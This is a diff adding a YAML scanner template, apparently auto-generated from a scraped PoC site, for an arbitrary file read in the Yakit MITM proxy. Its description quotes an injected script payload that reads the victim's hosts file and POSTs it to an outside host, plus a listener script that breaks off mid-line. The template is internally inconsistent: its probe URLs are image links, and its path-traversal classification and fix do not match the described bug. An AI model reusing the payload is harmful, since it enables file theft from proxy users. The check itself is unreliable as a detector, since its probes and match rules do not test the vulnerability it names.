@@ -1,0 +1,158 @@
+Id:
+VulnIde: 'vuln-Tss-4780'
+Name: 'Yakit任意文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/sz_mmbiz_png/OF9Ieq8TATc71LlcBt5FGOn2ibomGw7wMXX7dh9j86aZ7JA0WMoxwHSDdAwnMVSZLoF09zuiamTpkibBtLto8y8KA/640?wx_fmt=png&wxfrom=5&wx_lazy=1&wx_co=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/sz_mmbiz_png/OF9Ieq8TATc71LlcBt5FGOn2ibomGw7wM1RvwO5nnYhpX3aKZeCDdziaCEcOSDfbIcu2wNe27x7aTsPgBXo8KTsQ/640?wx_fmt=png&wxfrom=5&wx_lazy=1&wx_co=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Yakit任意文件读取
+  
+  【复现要点（语料节选）】
+  %3Cbr%3EYakit任意文件读取%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3E详情可参考原文 有截图复现
+  原文链接：https://mp.weixin.qq.com/s/IQekVs-UU2Slh6V_frpaug
+  前言：
+  yakit是近年新兴的一个BurpSuite平替工具，和burp的区别就在于数据包放过去不用配置ip端口协议这些，但是yakit跑起来感觉卡卡的，远不如burp那么流畅，近期yakit爆出了一个任意文件读取漏洞，此漏洞通过在网页嵌入js代码实现读取yakit使用者设备上的文件
+  触发版本：
+  引擎版本%3C Yaklang 1.2.4-sp2
+  漏洞条件：
+  使用yakit的MITM代理并且启用任意插件
+  Pyload:
+  %3Cscript%3E
+   const xhr = new XMLHttpRequest();
+   xhr.open("POST", "http://yakit.com/filesubmit");
+   xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+   xhr.send(`file={{base64enc(file(C:\\Windows\\System32\\drivers\\etc\\hosts))}}`);
+  %3C/script%3E
+  监听脚本
+  #! /bin/python3
+  import socket
+  # 监听地址和端口
+  host = '0.0.0.0'
+  port = 23800
+  # 创建socket服务器
+  server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+  server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+  # 绑定并监听端口
+  server.bind((host, port))
+  server.listen()
+  # 接收连接并监听请求
+  print("Listening...")
+  while True:
+   # 接收客户端连接请求
+   client, address = server.accept()
+   print(f"Connected by {address}")
+   # 读取客户端请求数据
+   request = ''
+   while True:
+   input_data = client.recv(1024).decode('utf-8')
+   request += input_data
+   if len(input_data) %3C 1024:
+   b
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-5723）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105723
+  https://mp.weixin.qq.com/s/IQekVs-UU2Slh6V_frpaug
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Yakit任意文件读取
+    Description: |
+      【语料描述】Yakit任意文件读取
+      
+      【复现要点（语料节选）】
+      %3Cbr%3EYakit任意文件读取%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3E详情可参考原文 有截图复现
+      原文链接：https://mp.weixin.qq.com/s/IQekVs-UU2Slh6V_frpaug
+      前言：
+      yakit是近年新兴的一个BurpSuite平替工具，和burp的区别就在于数据包放过去不用配置ip端口协议这些，但是yakit跑起来感觉卡卡的，远不如burp那么流畅，近期yakit爆出了一个任意文件读取漏洞，此漏洞通过在网页嵌入js代码实现读取yakit使用者设备上的文件
+      触发版本：
+      引擎版本%3C Yaklang 1.2.4-sp2
+      漏洞条件：
+      使用yakit的MITM代理并且启用任意插件
+      Pyload:
+      %3Cscript%3E
+       const xhr = new XMLHttpRequest();
+       xhr.open("POST", "http://yakit.com/filesubmit");
+       xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+       xhr.send(`file={{base64enc(file(C:\\Windows\\System32\\drivers\\etc\\hosts))}}`);
+      %3C/script%3E
+      监听脚本
+      #! /bin/python3
+      import socket
+      # 监听地址和端口
+      host = '0.0.0.0'
+      port = 23800
+      # 创建socket服务器
+      server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+      server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+      # 绑定并监听端口
+      server.bind((host, port))
+      server.listen()
+      # 接收连接并监听请求
+      print("Listening...")
+      while True:
+       # 接收客户端连接请求
+       client, address = server.accept()
+       print(f"Connected by {address}")
+       # 读取客户端请求数据
+       request = ''
+       while True:
+       input_data = client.recv(1024).decode('utf-8')
+       request += input_data
+       if len(input_data) %3C 1024:
+       b
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-5723）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-5723)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-5723). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
